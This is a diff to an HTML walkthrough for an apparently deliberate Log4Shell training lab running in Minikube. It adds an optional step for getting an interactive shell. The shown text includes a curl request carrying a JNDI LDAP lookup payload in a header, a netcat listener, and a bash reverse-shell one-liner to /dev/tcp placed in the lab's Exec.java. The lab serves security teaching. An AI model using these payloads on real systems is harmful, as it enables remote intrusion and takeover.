@@ -54,6 +54,16 @@ docker run --rm -v "$PWD":/w -w /w eclipse-temurin:17-jdk javac Exec.java</code>
               <pre><code>curl -sS \\
   -H 'X-API-Version: \${jndi:ldap://&lt;host-ip-reachable-from-minikube&gt;:1390/k01}' \\
   http://madgoat.tech/api/goat4shell-unsafe/goatShell</code></pre></li>
+            <li><p><strong>Optional: get an interactive shell.</strong> The payload runs its command with <code>sh</code>, which is <code>dash</code> in this image and has no <code>/dev/tcp</code>. Change the command to <code>bash</code>, which the image includes, and point it at a listener on your own machine.</p>
+              <ol>
+                <li><p>On your machine, start a listener on a port the Minikube pods can reach, for example <code>4444</code>.</p>
+                  <pre><code>nc -lvnp 4444          # Linux (GNU netcat)
+nc -l 4444             # macOS (BSD netcat)</code></pre></li>
+                <li><p>In <code>scripts/jndi-lab/Exec.java</code>, replace the <code>sh</code> command string with this line, using your machine's IP address reachable from Minikube. Recompile and restart the HTTP server as in step 1.</p>
+                  <pre><code>new ProcessBuilder("bash", "-c", "bash -i &gt;&amp; /dev/tcp/&lt;your-ip&gt;/4444 0&gt;&amp;1").start();</code></pre></li>
+                <li><p>Send the lookup from step 5 again. The listener shows a prompt. Run the privilege checks there, for example <code>id</code> and <code>grep Cap /proc/self/status</code>.</p></li>
+              </ol>
+              <p>Use this only in the disposable lab. Close the listener when you finish.</p></li>
             <li><p>Read the marker from the pod. This does not open a shell.</p>
               <pre><code>kubectl exec deployment/mad4shell-unsafe -- cat /tmp/k01-jndi-proof.txt</code></pre></li>
             <li><p>Clean up. Stop both servers, remove the environment variable, and run <code>kubectl exec deployment/mad4shell-unsafe -- rm -f /tmp/k01-jndi-proof.txt</code>.</p></li>
